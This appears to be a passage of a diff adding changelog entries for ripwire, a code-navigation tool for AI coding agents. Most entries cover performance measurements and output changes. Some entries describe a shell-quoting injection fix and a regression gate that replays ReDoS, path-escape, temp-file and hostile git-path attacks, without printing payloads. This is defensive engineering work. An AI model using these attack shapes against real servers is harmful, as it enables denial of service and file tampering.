+  each write reads its own name's bucket. The bucket is a LIST in the walk's order, never a set: the
+  pick is the innermost enclosing declaration, an order-dependent choice whose ties are broken by node
+  start byte. Driver: angular's in-tree 2.8 MB `.github/actions/deploy-docs-site/main.js`, a real
+  minified bundle. Counter: 1,930 writes x 6,671 declarations = **20,388,891** inner iterations, 3.09%
+  of the run; after, **286,280** (one hash per write, one bucket insert per declaration, and only the
+  same-name declarations walked), and the corpus retires 2.98-3.00% fewer instructions
+  (11.677 G vs 12.037 G, 3 interleaved reps).
+- **Row 13, the L3 fn-pointer clobber sweep — HOT at 1.6%, fixed.** `bindsFinalize` asked "does this
+  var have a recognizable fn binding anywhere in this file?" by scanning the whole positive list per
+  candidate. Nothing reads WHICH positive answered, so the positives go into one `HashSet`. Driver:
+  cpython's generated `Python/executor_cases.c.h`, 1.04 MB in tree — **not** the "C file with thousands
+  of function-pointer assignments" the audit imagined, which exists nowhere in the 41 local corpora
+  (the worst hand-written one, cpython `Modules/posixmodule.c`, reaches 842 x 48 = 39,306). Counter:
+  1,890 x 2,613 = **3,898,185** inner iterations, 1.60% of the run; after, **4,503** (2,613 set inserts
+  plus 1,890 lookups), and the corpus
+  retires 1.58-1.62% fewer instructions (6.077 G vs 6.176 G, 3 interleaved reps).
+- **Row 14, Rust `finishFn` — COLD at 0.20%, unchanged.** Two `std::ranges::count` calls over a
+  function's bound names per pending row. The audit suggested a set. **A set would be wrong**: the first
+  call is a membership test (`> 0`), but the second's value is read as 0, exactly 1, or more than 1 —
+  a parameter *rebound* somewhere in the function is never a function value, which only a multiplicity
+  can say. A `HashSet` loses precisely that. It is also not hot: the audit's "a 3K-line Rust fn is ~1e7"
+  is realized nowhere in tree. The whole of zed (122 MB of Rust) totals 4,259,655 element visits against
+  19.92 s of user CPU, nushell 1,491,519 against 4.34 s, and the single worst Rust file anywhere local,
+  `zed/crates/editor/src/element.rs` (581 KB), 377,205 — which the doubling instrument priced at 0.196%
+  of that file's own ingest, with the measurement deliberately over-counting (it runs the parameter
+  `find` unconditionally, which the real loop does not).
+- **Row 16, MCP `fetch_body` by name — COLD at 0.04%, unchanged.** The dedup of distinct handles across
+  a name's matches is a linear `find` over a growing vector. On the audit's own driver, one warm
+  `fetch_body` call for `print` over the whole 2.8 GB llvm-project, the name has 1,791 matches and the
+  finds run **1,413,834** comparisons — 1.10 G of 2,743 G retired instructions, which is 0.040% of the
+  call and an order of magnitude BELOW that run's own rep-to-rep variance (+-11 G). `llvm/lib` alone is
+  0.025%, and the largest name there (`print`, 550 matches) is 127,232 comparisons. The quadratic is
+  real and would matter at a far larger match count; at every count that exists it is noise.
+
+`test/quadmembershipscalecheck.sh` is the new scaling gate for the two fixes. It pins the answers first
+(including the innermost-declaration pick and, for row 13, the membership itself: `&fn` escaping into a
+mutator with two vars that both bind `&alpha`, so the set must answer yes for one and no for the other),
+then bounds each site's share of its fixture's ingest and its 4x step on the ISOLATED cost, from user CPU
+only. Every arm was proven red on origin/main's binary (share 591% and 268% against a 160% cap; 16.1x
+and 16.8x steps against an 8x cap) with the answer arms still passing there, and the two rules carry
+self-tests on those measured pairs so a "must not exceed" bound is shown able to say no.
+
+Byte identity, the whole bar for three ingest-side rows: the default map is byte-identical to
+origin/main's binary on angular's bundle, cpython's `executor_cases.c.h`, eslint, koa, fastify, vscode,
+tmux, libzmq and all of cpython, as are `--for` on eslint and vscode and `--lint` on tmux — twelve
+comparisons, zero bytes moved.
+
+One finding the audit did not list, reported and NOT fixed here: the same JS walk pays a second,
+unrelated super-linear cost on a single `let a0,a1,...,aN;` — the shape real minified code actually uses.
+The per-declarator const-ness test (`kinds.hasChild( statement, JsK::KwConst, ... )`) rescans that one
+declaration's whole child list, so the walk costs O(declarators^2) per declaration. Measured on the
+fixed binary with 8,000 names held constant and the declarators per `let` swept: 0.13 s at 1, 0.19 s at
+100, 0.43 s at 500, 0.72 s at 1,000, 2.48 s at 4,000, 4.88 s at 8,000 — linear in the group size, so
+N x G overall, and on that fixture 24x the cost of row 12 itself. It is a different mechanism (a
+tree-child rescan, `test/childwalkscalecheck.sh`'s family), its share on a real bundle was NOT measured,
+and this gate's fixture spells one `let` per name so that row 12's own cost is what it reads.
+
+### Changed — three suspected super-linear sites in the output renderer measured, all three COLD; two of the audit's descriptions corrected
+
+A static audit listed three rows in `src/serialize.h` as super-linear. Each was read, instrumented with a counter, and costed before anything was changed. All three are **COLD** — under 1% of their own verb's cost on the audit's own named driver input — so the renderer is unchanged and this entry is a record of three measured non-changes plus two corrections to the audit. Each verdict is written down beside the code it judges (`packLego`'s doc comment, and the two smaller sites inline) so the next audit does not re-litigate them.
+
+Method, stated once because the verdicts rest on it. This host runs other jobs; load average sat between 5 and 38 during the measurement, so no wall-clock number decides anything here. The instrument is **instructions retired** (`/usr/bin/time -l`), and a plain base-vs-ablated delta could not see any of these: the baseline's own spread was 2.2-4.6% of the verb, with occasional cold-reparse samples 4x higher when a concurrent build evicted the corpus's cache blobs. So each site's own work was **amplified** K extra times behind an env knob and the slope taken — `(I[repeat=K] - I[repeat=0]) / K` is one set of the suspect work, measured against the verb it sits in. Counters and knobs were removed before commit; the committed diff is comments only, and the binary is byte-identical to `origin/main`'s over 15 command pairs (`--for`, `--lego`, `--expand` and the default map, on llvm-project, django, rails, go, rust-analyzer, vue-core and this repo).
+
+- **Row 15 — the lego builder's contract extraction (0.38% CLI, 0.85% MCP).** `packLego` scans `ing.symbols` whole once per kept interface row, so `keep x symbols`. On llvm-project (377,399 symbols) one `--for` answer makes 24 such scans — 12 interfaces x the two renders a `--for` performs — for 9,057,576 symbol visits, costing 76.8e6 instructions on the CLI and 78.7e6 under the MCP server. That is 0.38% of a warm CLI `--for` (20.27e9 instr) and **0.85%** (0.76-0.92% over the sample envelope) of a warm MCP `for` call (9.26e9 instr), which is the tightest denominator available: the index is resident, so the call pays no ingest and no graph rebuild. Under the bar on both, and this repo reads 0.024%. **CORRECTION:** the audit named "a `--lego` with a large `--top`" as the driver. No such driver exists. `topN` is a literal at every one of `packLego`'s five call sites — 1 for the targeted `--lego=TYPE`, 12 for the ranked `--for` bundle — and no flag reaches it, so the product is capped at 12 scans per call at compile time. "Cap is `topN`" is right in name; the cap is a constant, not a knob.
+- **Row 17 — `renderWholeFiles`' file dedup (0.0013%).** A linear `std::find` over `fileOrder` per node, so `nodes x distinct files`. At the default budget `<bodies>` is dropped and `expandAutoServeScope` never calls the function at all (`--expand=size`/`reset`/`getName` on llvm-project, 380-406 matches each: counter 0). The widest input that does reach it, `--expand=getName --pack-budget-bytes=2000000`, gives 406 nodes over 249 distinct files = 49,555 comparisons, costing 270e3 instructions against a 20.80e9-instruction verb. Three orders of magnitude under the bar, and structurally so: the loop immediately after reads each of those 249 files whole off disk, so no membership index could pay for its own line. **CORRECTION:** the audit's note — "the function has no caller in the `.h` files and its node list is a small selection" — invited the reading that this is dead code. It is live. `--uses=renderWholeFiles` returns exactly one call site, `main.cpp`'s `runDefaultMap`, where `--expand`'s serving-mode chooser prices the whole-file candidate against the bundle; a `.cpp` caller is why a `.h`-only search missed it. The "small selection" half is accurate: on this repo the site peaks at 209 comparisons.
+- **Row 18 — `sameAsSourceOf` and its caller loop (0.0079%).** Two linear walks over the rows already printed, once per row, so `rows^2` string compares. The caller's own comment says "tens of rows" and it is right: 40 rows and 1,084 comparisons on a default `--for`, 14,478 at the widest reachable, costing 1.58e6 instructions against a 20.04e9-instruction verb. The audit's "budgeted sigs" understates the input slightly — `forTopN` does read `--pack-top-n` — but `adaptiveCut` and `relevanceFloorCut` clamp the row count back to about 137 whatever is asked for (`--pack-top-n=200` gave 137 rows, 1000 gave 135, 4000 gave 133), so the quadratic tops out near 14.5e3 compares.
+
+Deliberately left out. **No fix and no scaling gate for any of the three.** A gate asserting that 4x input costs at most 8x the counter would be red on this code by construction, and a fix to a cold site is cost without a payer. What is recorded instead is the shape each fix would take, for whoever revisits it: row 15 wants the `Method` symbols bucketed by `fileId` once per `packLego` call, with buckets filled in ascending id so the `++shown > maxMethods` cut keeps its emit order and the answer stays byte-identical. Row 18 is the interesting one — the audit proposed hashing the sig text to its first `n=`, which serves the `find_if` but **not** the `any_of`: the ambiguity test keys on the `n=` of the *first* earlier row carrying this text and compares it against every other row's `n=`, so the vector has to stay the ordered truth and an index would need a second side-table from `n=` to "did a different text print under it". Two tables, not one, for 137 rows.
+
+One incidental finding for anyone else writing these notes: the `tangle` kind reads `Symbol::loc`, which counts **physical** lines, so ten lines of comment inside `packLego`'s body moved its tangle score 10.5 -> 10.6 and gated `qd-range`. Row 15's note therefore rides the function's doc comment rather than the scan. Comment-only lines are free for the `verbosity` kind (`codeLinesInBody`) but not for `tangle`.
+
+A fourth site is not being reported: every other linear `find`/`find_if`/`any_of` in `serialize.h` was read, and the ones that look like this shape are not it — the stem-row `any_of` scans one file's own printed rows, and `headRoundRobinOrder`'s two `find`s scan lists bounded at `kHeadRoundRobinRows` (8), which its own comment already says.
+
+### Documented — `--quality-delta` can take minutes on a loaded machine
+
+The quality-bar skill's loop now says to give `--quality-delta` a long tool timeout instead of letting it go to the background and polling for the result.
+
+### Changed — four rescan-from-start scans in `--quality-delta` are linear, and three the audit flagged are not worth changing
+
+A static audit of `src/quality.h` (2026-11-28) listed seven places where a scan restarts from the beginning of a container inside a loop. It timed none of them. This release fixes the four that a counter shows are quadratic *and* that cost over 1% of the verb on their own driver input, leaves three alone with the measurement that says so, and adds one gate that holds all four fixes to "4x the input costs at most 8x the work".
+
+**How this was measured, and why not with a clock.** The host these numbers come from runs other jobs: load average moved between 4 and 110 on 18 cores inside the afternoon the work took, which shifts a 4x-input step by more than a quadratic does. So each audited scan now counts its own inner step — a byte read, a span tested, an entry compared — into a process-global struct emitted on stderr under `RIPWIRE_TEST_QUALITY_SCAN_COUNTERS=1` (test-only; a run without the variable emits nothing and pays one relaxed atomic add per counted step). Counts decide the scaling; **instructions retired** (`/usr/bin/time -l`), which is not load-sensitive, decides the fraction of the verb. Every "4x" below is a count and every "%" is an instruction measurement of the same binary pair.
+
+- **A defect site's line number and its owning definition, once per file instead of once per site** (`defectSitesOf`, `enclosingDefOf`). The line number was `std::count` from the top of the file per site, and the owner came from a walk over every definition of the file, also per site — both `(sites of a file) x (size of that file)`. Now: the file's newline offsets in one pass with a binary search per site, and the file's definition spans in one start-ordered table carrying a running maximum end, so a query stops at nesting depth. On one generated file of 4,000 sites, 560,140,100 → 337,798 line reads and 16,000,000 → 7,999 span tests; **18.3% of the verb's instructions**, the largest of the seven. On real trees with a 300-definition change: django 3,444,858 → 307,144, ripwire's own C++ 27,121,738 → 11,911,863, rust-analyzer 3,365,900 → 25,598. Two things are deliberately *not* claimed: the stop rule prunes but does not bound (a file whose definitions all start at byte 0 is still walked end to end), and at 250 sites the fix is inside the noise, because building the table is not free. The sites arrive as a *concatenation* of several scanner passes and are not sorted by offset, so the fix is a table and not a running counter — a running counter would mis-number every appended site, and the gate has the arm that catches it.
+- **The defect-credit probe and the similar-arguments probe keyed instead of scanned** (`appendDefectShapeRows`, `appendSimilarArgsRows`). Both walked a growing vector per item: 127,992,000 → 16,000 compares at 16,000 new defect sites (**1.65%** of the verb, rising with input because the term is quadratic), and 3,500,500 → 1,000 compares at 1,000 perturbed definitions (**1.59%** for the two rows together on that driver, of which this is the larger part — stated as the split it is, not as a per-row number that was not measured separately). In both, the vector **stays** the ordered truth and gains a hash side-table, because the emitted row order is that vector's order and each probe mutates what it finds. A sibling lane on the same audit found a listed site where swapping the container would have changed behaviour rather than cost; these two are that shape, and were not swapped.
+- **The rename-heal membership test is a set** (`healDefectSites`). This one has no ordered consumer and dereferences nothing, so the vector itself became a `HashSet`. 135,990,000 → 20,000 compares on a 20,000-file rename, **2.88%** of the verb — and a *negative* reading at 800 renames, which is the honest shape of it: COLD on an ordinary pull request, HOT on the rename wave the audit named. Driving it took two wrong fixtures, both recorded in the gate: the aliases are git rename records, so no non-git tree reaches the function, and the sidecar baseline is HEAD's, so the rename must be staged and **uncommitted** — a committed `git mv` measures zero.
+
+**Three rows deliberately unchanged, with the readings.** The audit's whole-corpus scan per Rust `Drop::drop` method is real but **COLD**: 2,842,899 span tests on rust-analyzer against 97.7e9 instructions retired, under 0.3% (about 0.29%) even pricing a test at 100 instructions, so it is left exactly as it was. `MoveIdentities::matchNearMoves` (candidates x vacated sketches) and `shrinkOnlyWhy`'s clamped LCS **were not reached at all** by any driver built for this work — three real repositories with a 300-definition change, a 600-file plain rename, a 300-file git rename, and a purpose-built shrinking clone-pair fixture all measured zero. That confirms the audit's own claim for the first (it needs a mass rename or a reformat-and-split) and leaves the second where the audit left it: the cap is real (at most four members, so at most twelve LCS compares of at most 4096x4096 cells per candidate group) and the cost is still **unmeasured**, because the rule only runs over clone rows that *gate*, which none of these fixtures produced.
+
+Output is unchanged, byte for byte: `--quality-baseline` and `--quality-delta` on Python, C++ and Rust trees, clean and with an identical perturbation, against a binary carrying the counters and none of the fixes. The baseline comparison excludes the `producer <sha>` line, which any edit to this file moves by construction. Gate: `test/qualityrescanlinearcheck.sh`, whose five ratio arms were each proven red against that instrument-only binary at roughly 16x, with its correctness and premise arms still green.
+
+### Changed — an in-process re-ingest no longer recompiles the tags queries the process already holds
+
+Every ingest compiled the `tags.scm` query of each grammar its changed files needed, even when an earlier ingest in the same process had compiled it already. A one-shot CLI run ingests once, so it never paid twice, but a long-lived MCP server does: each applied edit ingests before the write and again after it, and every one of those ingests recompiled the cpp query and then deleted the copy it displaced. On 60 applied edits to one-file corpora in one server, an edit took 381–408 ms before and 130–197 ms after (a dev build at load 23–35, so read the ratio, not the absolutes), and `mcpframehonestycheck` went from 94 s to 36 s. The process-wide query cache is keyed by grammar, and each grammar names one query (now a `static_assert`), so the prewarm now compiles only the grammars the cache lacks. A grammar whose compile failed is cached as empty and is compiled again, so its stderr disclosure repeats on every ingest as before. Answers are byte-identical: `test/querycachereusecheck.sh` compares a two-edit MCP session against the old recompile path (`RIPWIRE_FAULT_QUERY_RECOMPILE=1`, non-NDEBUG builds) and reads the new `RIPWIRE_STATS` line `ripwire: stats query-reuse ingest=K needed=N held=H compiled=C`, which every ingest after a process's first prints.
+
+### Fixed — a verbatim question with an apostrophe runs safely, and a short off-index scan no longer grades `--grep` exact
+
+The workflow text, the README block and the orient skills now read `--for='<the question word for word, each ' as '\''>'`. Before, one apostrophe in the question (what's, don't) broke the shell line, and two re-opened the quoting, so a `$(...)` or backtick between them ran in the agent's shell. With each `'` written as `'\''`, any question reaches ripwire byte for byte and nothing in it runs. The hook text grows by 6 bytes (1,705 to 1,711). Gate `test/workflowhookcheck.sh` (V6) runs every shipped copy of the clause under sh, bash and zsh.
+
+`--grep`, the MCP `grep` tool and the routed `--for` find-literal answer also scan unindexed text files. When that scan was short, they still said `complete="1" set="exact"` with `stop=`, so an agent was told to stop when the only other hit could be in a file that was never read. A short scan is one where a file could not be read, the crawl's candidate list was cut at 500 a class, or the scan stopped at its hit budget. The answer is now `set="floor" why="short"` with no `complete=` and no `stop=`, and `unindexed_files_skipped=`, `unindexed_candidates_capped=` or `scan_degraded=` names the cause, as before. In a sample of 40 repositories the candidate cut happened in 3 (ansible, cython, django). Gate `test/completecheck.sh` (19a-19e).
+
+### Fixed — `portablebuildcheck` arm #7 no longer blames an unrelated range-for for a local variable's name
+
+Arm #7 holds a portability rule: no range-for in `src/` may read through a temporary that only C++23 P2718 keeps alive, because GCC 13/14 do not implement P2718 and the same source segfaults there. It is a text pass, and it resolves a range-for's callee **by name** across the whole tree: a finding unless every declaration of that name returns a reference or a pointer.
+
+Two unrelated lanes hit the same false positive on the same day, both reported at `src/backhops.h:841` — `for( const std::uint32_t put : m_back.queue().putsIn( u ) )`, a line neither lane touches. That code is safe: `queue()` returns `const QueueHops&`, a reference to a live member, so there is no temporary, and `putsIn()` returns a `std::vector` by value, which the range-for's own `auto&&` lifetime-extends in every standard. What flipped it was the name `queue` acquiring a second, by-value meaning somewhere else in the tree:
+
+- **#822** added a local `std::vector<std::uint32_t> queue( nodeCount + 1, 0u )` in `src/pagerank.cpp`. A local declared with parenthesised initialisation reads, to a text pass, exactly like a declaration of a function `queue` returning a vector by value. Bisected one file at a time onto main's `src/`: that file alone flips the arm, and renaming those 7 tokens clears it with `backhops.h` untouched.
+- **#837** added `ClassLevelWalk::queue( NodeId )` in `src/resolve.h` — a genuine by-value declaration at class scope, on a class the range-for never names. Its head commit `b5f2cdafb` renamed the member to `queueNext` to escape the arm.
+
+Two fixes, each necessary, neither sufficient:
+
+1. **Scope.** A `RET NAME( … )` inside a **function body** is a local variable, not a declaration a call site could resolve to, and is no longer collected. The container/function-body distinction mirrors the one `test/lib/capdisclose.py` has drawn for cap sites since 2026-11-12.
+2. **Arity.** A C++ call cannot resolve to a declaration taking more required parameters than it passes arguments, so the zero-argument `m_back.queue()` cannot mean `bool queue( NodeId )`. Only declarations whose `(required, most)` parameter range admits the call's argument count are considered; `...` makes `most` unbounded, a defaulted parameter lowers `required`, and top-level commas only, so `std::map<int, int> m` is one parameter.
+
+Recall is unchanged: the planted control still finds exactly its four shapes (method, member path + method, subscript, undeclared callee), and an undeclared callee is still a finding, because unknown is not safe.
+
+Gate: the near-miss control gains all three shapes, and each is held by a different half — **(a)** #822's local, **(b)** #837's class-scope by-value declaration, and **(c)** a local whose initialiser passes as many arguments as the call site does, so arity cannot separate it and only scope can. Measured: with both filters the control is clean; with the scope filter removed it reds on (c); with the arity filter removed it reds on (b). (a) alone would not have proved the scope filter, because its local passes two arguments where the call passes none — the first version of this control had exactly that hole.
+
+Cross-checked against both lanes' real trees: main's `src/` plus #822's `pagerank.cpp` passes, and #837 **before** its rename (`b5f2cdafb^`) passes — so that rename would not have been needed.
+
+### Changed — the session-start workflow text asks for ranged Reads of the lines ripwire names
+
+The workflow text (`hooks/ripwire-workflow.md`, the README's "start each coding session" block, and the opt-in SessionStart
+hook) gains one line: "Read only the lines you need: for `path:L-E` or `l=`..`e=`, Read offset=L limit=E-L+1 (enough before an
+Edit), not the whole file." The same instruction is added to the `ripwire-orient` and `ripwire-navigate` skill bodies, and the
+opt-in subagent primer's first step now says to read the lines it names, not the files it ranks. Why: in 45 recorded Claude Code
+edit sessions, 37 Reads (in 28 sessions) went well past a symbol whose line range the answer had already printed, 17 of them
+whole-file Reads, and most were the Read Claude Code makes before an Edit; a Read of that line range is enough for the Edit.
+Cost: 131 bytes in the workflow text (1,324 B to 1,455 B) and 44 bytes in the primer; the skill listing and the
+`ripwire wrap claude` block are unchanged. Not measured yet: whether agents read narrower with the line, and what it saves.
+No saving is claimed.
+
+### Added — `RIPWIRE_READ_HINT=1`: the `--for` act line repeats its ranges as Read parameters (off by default)
+
+With `RIPWIRE_READ_HINT=1`, a `--for` act line `<act read="P:L-E,…"/>` also carries `Read="P offset=O limit=N|…"`, the same ranges in the shape of Claude Code's Read parameters, with three lines of margin on each side (O = max(1, L-3), N = E+3-O+1). The attribute is computed only from the act line's own `read=` value, including the ranges the edit-file form appends. One legend clause, and a short form in the default page-1 core legend, appear only when the attribute is printed. The tiny shape and MCP `for` carry it the same way. An act line whose paths hold a `|` (the item separator) gets no `Read=`. Off, which is the default (any value but exactly `1`), every answer is byte-identical to before.
+
+It ships off because an offline census of 357 logged agent sessions found little room for it: 20 Reads in 19 sessions read wider than an act range that covered them. The attribute adds a median of 251 bytes per act page, and it pays for itself only if about 30 % of those wide Reads follow it. The switch exists so a live A/B arm can measure that rate. Gate: `test/readhintcheck.sh`.
+
+### Changed — `--for` pointer rows in `<sigs>` keep the line range of the row they replace
+
+A `--for` answer prints some lower-ranked rows of `<sigs>` as pointers: a same-file sibling past answer row 10, a declaration whose definition is already listed (`ptr="twin"`), and a row that reaches only one end of a two-endpoint question (`ptr="side"`). These pointers used to name the file and the symbol but no lines. They now keep the `l=` and `e=` of the row they replace: `<t p="src/a.py" sym="f" l="120" e="164"/>`, and in the default row-line form `src/a.py 120-164 f` (a space before the range, because `path:120-164 name` with no signature is already a short definition row). The ranges never take another row's place: the answer is planned, cut and priced exactly as without them, and the finished page then gains them in page order while it stays within its stated ceiling (`budget_bytes=` on a paged page 1, or the token budget), so under a tight budget the lowest-ranked pointers go without. `est_tokens=` includes the ranges a page carries. A page carries one new legend clause defining the ranged line, only when such a line is on it. A pointer is unchanged when its row had no end line, when the same file holds two rows of that symbol (the pointer cannot say which one it names), or when the symbol starts with a digit (its line form would not read back); every other row is unchanged.
+
+To turn it off, set `RIPWIRE_READ_NARROW_A=0`: every answer is then byte-identical to the one served before this change (gate `test/readnarrowacheck.sh`).
+
+### Added — the Claude Code hook names the lines of a ripwire-ranged file on its first whole-file Read
+
+When a `--for` answer in the session listed a range of a file on its act line (`<act read="P:L-E,…"/>`), the first Read of that file with no `offset`/`limit` now gets one short note from `hooks/ripwire-nudge.sh`, for example `ripwire ranged cache.cpp: Read offset=117 limit=47 (lines 120-160), not the whole file.` The Read itself runs as asked. The hook never blocks it, never rewrites it, and never answers a permission prompt. The ranges come from the session's own transcript, so the hook stores nothing new. It stays silent on a ranged Read, on a file already read or edited in the session, on a second Read of the same file, and after a `--grep` hit (literal hits name no function span). It is also silent without `jq` or a transcript. `RIPWIRE_READ_NUDGE=0` turns it off. Gate: `test/readnudgecheck.sh`.
+
+### Fixed — the comparison table says which build its ripwire column came from
+
+The "How ripwire compares" header said "default settings" and named ripwire 0.7.0, but not that the
+ripwire column is a profile-guided release build. Only `docs/EVALS.md` §2b said so, behind a link, so
+a reader of the table could reasonably take the figures for a plain `cmake --build build` — which is what the
+Quick start recommends, and which this same file prices 6-16% slower cold. The header now
+names the build and points at `scripts/pgobuild.sh`. Prose only: no number in any table moved.
+
+### Changed — the call-graph build resolves references on up to eight worker threads, and the worker count is capped by the memory it would cost
+
+Building the call graph used to resolve every reference on one thread, and that loop was 51-55% of a cold
+index's wall clock on a large repository while the parse pool beside it reached 7.0x. It now runs N workers
+over contiguous whole-file ranges of the reference list.
+
+**Measured at the new default, on llvm-project** (180,650 tracked files; Release + LTO + PGO; the serial arm
+is the same binary with `RIPWIRE_RESOLVE_THREADS=1`, which is the one-worker path and creates no thread):
+cold index **29.55 s to 18.55 s (-37.2%)**, peak resident **3.711 GiB to 4.653 GiB (+25.4%)**. Method: three
+rotations, the whole worker ladder run twice inside each rotation so drift is shared and every count carries
+its own floor, medians of six runs, every run `--no-cache`. The floors were 5.3% at one worker and 3.0% at
+eight, so both figures clear their own noise by an order of magnitude. Peak resident is the trustworthier
+half: it held to 0.3% across runs where wall moved several percent.
+
+**The answer does not change, and that is checked rather than claimed.** All 30 runs of that sweep were
+byte-identical across 1, 2, 4, 8 and 18 workers, and `test/resolveworkercheck.sh` pins 1 / 2 / 3 / 17 workers
+plus a 17-worker run against itself. The order is fixed by construction, not by a sort: ranges are cut on file
+boundaries, assigned statically, and concatenated in worker-index order, so no result depends on which worker
+finished first. The edge accumulator's keys are disjoint per worker, so no float is ever summed across a
+worker boundary. The `RIPWIRE_STATS=1` ask counters are equal at one worker and at seventeen, while the memo
+work counters never fall.
+
+**Four terms choose the worker count, and the smallest wins.** One per core, or `RIPWIRE_RESOLVE_THREADS=<n>`;
+the work there is to split (under 20,000 references per worker the one-worker path runs inline, no thread
+created); the memory the workers would add; and a ceiling of **eight**, whatever the core count. The ceiling is
+there because the last step of the ladder is the bad one: 8 to 18 workers buys 3.4% more wall for 36% more
+peak resident. The memory term reads the hard limit the memory guard already defines - 65% of
+min(RAM, cgroup `memory.max`), or `--max-memory` / `RIPWIRE_MAX_MEMORY` - subtracts what indexing has already
+spent, and divides by a per-worker cost of 108 bytes per indexed symbol, calibrated on two corpora
+(envoy 171,803 symbols at 100.6 B/symbol, llvm-project 1,399,403 at 107.5 B/symbol, within 7% of each other).
+So a small container gets fewer workers than a workstation, and `RIPWIRE_STATS=1` prints which of the four
+terms chose the number as `cap=cores|work|memory|ceiling`.
+
+**What this does NOT mean.** Warm runs are unchanged: the graph build does not run warm, so nothing an agent
+pays per query moves. The seven verbs that skip the graph build entirely are unaffected. And these are figures
+from one machine and one corpus at the new default - the published comparison tables are measured separately,
+under their own protocol, and are not re-stated here.
+
+### Changed — `--for` confidence= gains a file-gap ground; the edit-file body form is on by default (`RIPWIRE_ROUTING=0` turns both off)
+
+`confidence="high"` used to need a 20 % adjacent score drop in the ranked head. A question with many terms gives a smooth BM25 sum, so 122 of 181 GA1/GA3 DEV answers were `low` with `margin_pct="0"`, including 51 whose top file was right. Now a head is also high when the best row of any other file trails `r=1` by 20 % or more; the header then says why with `file_gap_pct="N"` (present only when it grounds the level, defined in both legends). On GA1/GA3 DEV, high grows from 59 to 71 answers at the same 73 % top-file precision. It is never high over a homonym decline or an unproven anchor. Ranking and pages are unchanged.
+
+The edit-file body form (`RIPWIRE_BODIES_EDIT`, previously off) is now the default for an edit task: the top file's bodies become act ranges. On GA1 DEV: 0 items lost, the same gold ranges shown, page 1 −3 %. `RIPWIRE_BODIES_EDIT=0`/`=1` still decides when set.
+
+`RIPWIRE_ROUTING=0` serves the answer from before this change byte for byte. Gates: `test/routingcheck.sh`, `test/bodyeditcheck.sh`.
+
+### Fixed — a Rust call with a turbofish on a path function or a method is a call
+
+`W::assoc::<u8>(2)`, `crate::util::deep::<T>(x)` and `w.method::<u32>(4)` were not references at all: tree-sitter-rust wraps the callee in a `generic_function` node, and the Rust tags query read that wrapper only around a bare name (`free::<u32>(1)`). `--callers`, `--uses`, `--impact` and every verb built on the call graph missed these sites. On zed, `--callers=register_setting` listed 0 files and now lists 8, every file `rg` finds calling it (7, plus the definition's own file). `--callers=open_panel` went from 0 files to 9, `toggle_panel_focus` from 0 to 10 and `receive_notification` from 0 to 12, each also every `rg` caller file plus the definition's. The receiver's type and the path qualifier pick the definition exactly as they do for the same call written without the turbofish. A `macro_rules!` transcriber's `$w.m::<T>(..)` and `a::f::<T>(..)` are now calls of the macro too. A turbofish on a type segment (`Vec::<T>::new`) was already read and is unchanged. Gate: `test/rustturbofishcheck.sh`.
+
+Versions: kParserVer 342 → 344 (rich 345), so a warm cache from before this change re-parses. kCacheVersion unchanged.
+
+### Changed — `--for` routes a lookup question by its subject (where-defined to `--defs`, a quoted text to `--grep`)
+
+A `--for` question that asks where its subject is defined ("Where is `RequestHandler` defined?") is now answered by the defs verb on that subject: every definition the name binds, with its file and line, in place of a ranked page. A question that asks where a quoted text is ("Where is the \"connection refused\" message raised?") is answered by the grep verb on that text. The `<route/>` element names them as `kind="where-defined"` and `kind="find-literal"`, each defined in the answer's own legend. Questions that ask who calls, what breaks or what is dead keep their route, now on the subject the question names when the old reader took nothing or the name the question excludes (`as opposed to the \`X\` method`). A question about an import or a re-export hop keeps the unrouted `--for` answer and its `<reexports>` section.
+
+`--qsubject=report` (or `RIPWIRE_QSUBJECT=report`) keeps the subject on page 1 but routes as before; `--qsubject=off` turns both off. `test/subjectroutecheck.sh` holds it on C, C++, Python and TypeScript fixtures, including that `--qsubject=off` answers byte for byte as before.
+
+### Changed — one house ordered search replaces std::lower_bound and friends in every source file
+
+`rw::sortutil::lowerBound`, `upperBound`, `equalRange` and `binarySearch` (`src/infra/sortutil.h`) now carry every
+search over a sorted table in `src/` — the same contracts as the std algorithms, call shape for call shape, so output is
+byte-identical (21 of 21 answers compared old vs new on Django, CPython, Transformers and this repository, map, `--for`,
+`--quality-delta` and six other verbs). An integer key runs a branchless kernel (a conditional select, no mispredicted
+branch: 0.55-0.83x the time of `std::lower_bound` per lookup on an M2, 1 KB to 128 MB tables); every other key, text
+included, keeps std's own bisection, which the branchless loop did not beat over a string compare. A default-comparator
+text search now compares through `svLess`, so it can no longer trip the Linux sanitizer leg on libstdc++'s size
+subtraction.
+
+What it does NOT mean: a faster run. A sampling profile of whole runs put ordered search at 0.03-0.12 % of on-CPU time
+on every large repository measured, so the end-to-end effect is within noise; the value is one owned, gated search
+(`test/searchkernelcheck.sh` proves both kernels exact against std on every call shape) rather than speed.
+
+### Added — an integration gate replays the 2026-09-14 audit's five attacks against the real binary, both transports (#840, thanks @pt-act)
+
+The five audit fixes each had their own unit gate, and each passed. What none of them could say is whether the
+five compose in one binary — whether the regex screen still refuses on the CLI while the MCP `grep` verb stays
+literal-only, whether the edit pin still refuses on the tiers it pins, whether the atomic publish still ignores a
+planted temp name, whether hostile git paths still attribute to their author, and whether each transport still
+refuses past **its own** bound and then keeps serving. `test/auditregresscheck.sh` asserts exactly that and
+nothing else, against a purpose-built adversarial fixture (`test/fixtures/audit-reef/`): a one-line 128 KB
+ReDoS subject, a real minimal OOXML zip (a fake `PK\x03\x04` header would prove nothing about the markitdown
+branch), and a hostile git repo built at run time — a committed name containing `|`, a space or a newline does
+not survive every checkout path.
+
+Eight rows, one per (attack, transport) pair, each `repelled` and each required to carry **its own** expected
+shape in the captured output, not one shared sentence:
+
+- **A1 / CLI** — the structural-screen lead-in `refused, nothing was scanned:` (not the `refused, no hit is
+  reported` abandonment, and not the exit status, which reads identically for both).
+- **A1 / HTTP** — not a refusal. A structured empty result (`files=0 total=0 complete=true`) plus the positive
+  control that proves the tree really was scanned.
+- **A2 / stdio and HTTP** — `-32602` naming the workspace (`path outside workspace` on stdio, `outside this
+  server's workspace` on HTTP, with and without `--allow-remote-edits`), and the victim file byte-identical.
+- **A3 / stdio** — the victim outside the tree byte-identical, the edit still applied, and no temp residue.
+- **A4 / CLI** — every ownership row names the true author, with no forged author and no committer email.
+- **A5 / HTTP and stdio** — `413` plus the 8 MB sentence, and `-32600` plus the 32 MiB line-limit sentence, each
+  followed by a healthy answer.
+
+The report is emitted as real CSV and parsed as real CSV: one field legitimately contains `", "`, and an
+`awk -F', '` column counter reports that row as malformed when it is exactly right.
+
